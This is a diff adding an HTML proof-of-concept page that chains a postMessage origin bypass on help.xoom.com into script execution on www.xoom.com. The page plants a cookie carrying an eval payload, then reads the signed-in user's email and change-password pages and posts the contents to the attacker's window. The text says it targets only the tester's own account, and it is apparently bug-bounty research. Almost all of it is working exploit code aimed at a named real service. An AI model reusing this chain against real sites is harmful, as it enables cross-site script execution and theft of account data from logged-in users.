@@ -1,0 +1,50 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Account-leg demo — postMessage bypass on help.xoom.com</title>
+<style>body{font:15px system-ui;margin:24px;max-width:900px}#log{white-space:pre-wrap;border:1px solid #999;padding:10px;min-height:220px;font:12px ui-monospace,monospace}.bad{color:#b00}.ok{color:#060}</style>
+<h3>Signed-in leg: script on www.xoom.com reads the account pages</h3>
+<p>This page: <b id="me"></b> <span id="dotnote"></span></p>
+<p>Step 1 plants a <code>cookie_prefs</code> cookie from the help.xoom.com hole, then the same window goes to
+<code>https://www.xoom.com/profile/email</code>, where the banner code runs our script same-origin. Own account only, read-only.</p>
+<p><button id="b">Run</button> &nbsp; <span id="status" class="bad"></span></p>
+<p>Result:</p><div id="log"></div>
+<script>
+const TARGET='https://help.xoom.com/s/contactsupport?language=en_US';
+const LAND='https://www.xoom.com/profile/email';
+me.textContent=location.origin;
+dotnote.innerHTML=location.hostname.endsWith('.')
+ ? '<span class="ok">hostname ends with a dot — bypass can fire.</span>'
+ : '<span class="bad">no final dot — add one or Xoom ignores the messages.</span>';
+const log=s=>{document.getElementById('log').textContent+=s+'\n'};
+const status=(s,b)=>{const e=document.getElementById('status');e.textContent=s;e.className=b?'bad':'ok'};
+
+// Runs on www.xoom.com. No semicolon, no double quote, no < or >, no percent sign.
+const code="window.ZQ={o:location.origin,p:location.pathname,out:{}},fetch(`/profile/email`,{credentials:`include`}).then(function(r){return r.text().then(function(t){window.ZQ.out.email={s:r.status,u:r.url,n:t.length,hasEmail:/[a-z0-9._-]+@[a-z0-9.-]+/i.test(t),snip:t.slice(0,300)},window.opener.postMessage({zq:window.ZQ},`*`)})},function(e){window.ZQ.out.email=String(e),window.opener.postMessage({zq:window.ZQ},`*`)}),fetch(`/profile/change-password`,{credentials:`include`}).then(function(r){return r.text().then(function(t){window.ZQ.out.pw={s:r.status,u:r.url,n:t.length,hasPw:/password/i.test(t),hasCsrf:/csrf/i.test(t)},window.opener.postMessage({zq:window.ZQ},`*`)})},function(e){window.ZQ.out.pw=String(e)}),document.title=`zq on ${location.origin}`//";
+const prefs="'}eval(document.cookie.split('#')[1]);{'";
+const enc=s=>encodeURIComponent(s).replace(/'/g,'%27');
+const value=enc('T=0"}')+'&tenant=xoom&tenantData='+enc(JSON.stringify({cookiePrefsString:prefs}))+'#'+code;
+const cookie='cookie_prefs='+value+'; Domain=.xoom.com; Path=/; Secure; SameSite=Strict; Max-Age=600';
+
+function inXoom(c){
+  if(window.__zq)return; window.__zq=1;
+  document.cookie=c; window.__zqset=location.origin;
+  opener.postMessage('zq-planted','*');
+}
+
+let w=null,t=0;
+b.onclick=()=>{
+  w=open(TARGET); if(!w){status('popup blocked',true);return}
+  status('help window opened',false);
+  const js='(('+inXoom+')('+JSON.stringify(cookie)+'),function(){return {label:"PoC"}})';
+  const msg=JSON.stringify({event:'force:showToast',arguments:{title:'PoC',mode:'dismissible',type:'info',message:'PoC',messageTemplate:'PoC {0}',messageTemplateData:[{exprType:'FUNCTION',byValue:false,args:[],code:js}]}});
+  let n=0;
+  addEventListener('message',e=>{
+    if(e.origin==='https://help.xoom.com'&&e.data==='zq-planted'){
+      clearInterval(t); status('cookie planted — going to '+LAND,false);
+      setTimeout(()=>{w.location=LAND},1500);
+    }
+    if(e.data&&e.data.zq){log(JSON.stringify(e.data.zq,null,1));status('result received from '+e.origin,false)}
+  });
+  t=setInterval(()=>{if(++n>300||w.closed)return clearInterval(t);w.postMessage(msg,'*')},1500);
+};
+</script>
